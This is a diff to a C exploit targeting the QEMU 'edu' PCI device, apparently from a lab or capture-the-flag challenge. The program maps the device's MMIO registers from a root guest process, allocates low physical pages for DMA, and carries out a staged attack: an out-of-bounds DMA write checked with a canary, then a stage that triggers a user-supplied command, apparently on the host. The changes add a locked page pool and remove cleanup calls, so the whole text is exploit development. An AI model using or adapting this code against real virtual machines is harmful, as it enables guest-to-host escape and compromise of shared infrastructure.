@@ -9,6 +9,7 @@
 #include <string.h>
 #include <stdarg.h>
 #include <sys/mman.h>
+#include <sys/resource.h>
 #include <unistd.h>
 
 #define EDU_VENDOR_ID 0x1234
@@ -44,7 +45,7 @@
 
 #define CANARY_MAGIC 0x4733366D61696431ULL
 #define LOW_PHYS_LIMIT ((uint64_t)1 << 28)
-#define LOW_PHYS_TRIES 65536
+#define POOL_PAGES 32768
 
 __attribute__((noreturn)) static void die(const char *fmt, ...)
 {
@@ -65,6 +66,11 @@ static inline void mmio_w32(volatile void *bar, uint32_t off, uint32_t v)
 static inline uint32_t mmio_r32(volatile void *bar, uint32_t off)
 {
     return *(volatile uint32_t *)((char *)bar + off);
+}
+
+static inline uint64_t mmio_r64(volatile void *bar, uint32_t off)
+{
+    return *(volatile uint64_t *)((char *)bar + off);
 }
 
 static inline void mmio_w64(volatile void *bar, uint32_t off, uint64_t v)
@@ -174,24 +180,36 @@ struct pagebuf {
     size_t size;
 };
 
+static struct pagebuf pool;
+static size_t pool_next;
+
+static void pool_init(void)
+{
+    struct rlimit rl = { RLIM_INFINITY, RLIM_INFINITY };
+    setrlimit(RLIMIT_MEMLOCK, &rl);
+    size_t len = (size_t)POOL_PAGES * sysconf(_SC_PAGESIZE);
+    pool.virt = mmap(NULL, len, PROT_READ | PROT_WRITE,
+                     MAP_PRIVATE | MAP_ANONYMOUS | MAP_POPULATE, -1, 0);
+    if (pool.virt == MAP_FAILED)
+        die("pool mmap: %s", strerror(errno));
+    if (mlock(pool.virt, len) < 0)
+        die("pool mlock: %s", strerror(errno));
+    pool.size = len;
+}
+
 static struct pagebuf dma_alloc_low(void)
 {
     size_t ps = sysconf(_SC_PAGESIZE);
-    for (int i = 0; i < LOW_PHYS_TRIES; i++) {
-        struct pagebuf b;
-        b.virt = mmap(NULL, ps, PROT_READ | PROT_WRITE,
-                      MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
-        if (b.virt == MAP_FAILED)
-            die("mmap dma page: %s", strerror(errno));
-        memset(b.virt, 0, ps);
-        b.phys = virt_to_phys(b.virt);
-        if (b.phys < LOW_PHYS_LIMIT && mlock(b.virt, ps) == 0) {
-            b.size = ps;
+    for (; pool_next < POOL_PAGES; pool_next++) {
+        void *v = (char *)pool.virt + pool_next * ps;
+        uint64_t phys = virt_to_phys(v);
+        if (phys < LOW_PHYS_LIMIT) {
+            struct pagebuf b = { v, phys, ps };
+            pool_next++;
             return b;
         }
-        munmap(b.virt, ps);
     }
-    die("no mlocked page below 256 MiB after %d tries", LOW_PHYS_TRIES);
+    die("pool exhausted: no page below 256 MiB");
 }
 
 static void dma_run(volatile void *bar, uint64_t guest_phys,
@@ -241,8 +259,6 @@ static void sanity_roundtrip(volatile void *bar)
     if (memcmp(src.virt, dst.virt, strlen(msg)) != 0)
         die("DMA roundtrip mismatch");
     printf("[+] DMA roundtrip ok\n");
-    munmap(src.virt, src.size);
-    munmap(dst.virt, dst.size);
 }
 
 static struct pagebuf leak_timer(volatile void *bar)
@@ -268,16 +284,13 @@ static void do_stage1(volatile void *bar)
     struct pagebuf pg = dma_alloc_low();
     *(uint64_t *)pg.virt = CANARY_MAGIC;
     dma_run(bar, pg.phys, canary_off, 8, EDU_DMA_FROM_PCI);
-    uint64_t reg = mmio_r32(bar, EDU_REG_DMA_DST);
-    reg |= (uint64_t)mmio_r32(bar, EDU_REG_DMA_DST + 4) << 32;
+    uint64_t reg = mmio_r64(bar, EDU_REG_DMA_DST);
     printf("STAGE1-OOB-WRITE reg=0x%016llx expected=0x%016llx\n",
            (unsigned long long)reg, (unsigned long long)CANARY_MAGIC);
     if (reg != CANARY_MAGIC)
         die("oob write canary mismatch");
     mmio_w64(bar, EDU_REG_DMA_DST, EDU_DMA_START);
     printf("STAGE1-OK\n");
-    munmap(leak.virt, leak.size);
-    munmap(pg.virt, pg.size);
 }
 
 static void do_stage2(volatile void *bar, const char *cmd)
@@ -313,16 +326,13 @@ static void do_stage2(volatile void *bar, const char *cmd)
     printf("STAGE2-TRIGGERED cmd=%s\n", cmd);
     fflush(stdout);
     dma_trigger_nowait(bar, EDU_DMA_FROM_PCI);
-
-    munmap(leak.virt, leak.size);
-    munmap(cmdpg.virt, cmdpg.size);
-    munmap(payload.virt, payload.size);
 }
 
 int main(int argc, char **argv)
 {
     if (geteuid() != 0)
         die("run as root");
+    pool_init();
     if (argc < 2 || (strcmp(argv[1], "stage1") && strcmp(argv[1], "stage2")))
         die("usage: %s stage1|stage2 [cmd]", argv[0]);
     if (EDU_DMA_TIMER_OFF == 0 || EDUSTATE_DMABUF_OFF == 0)
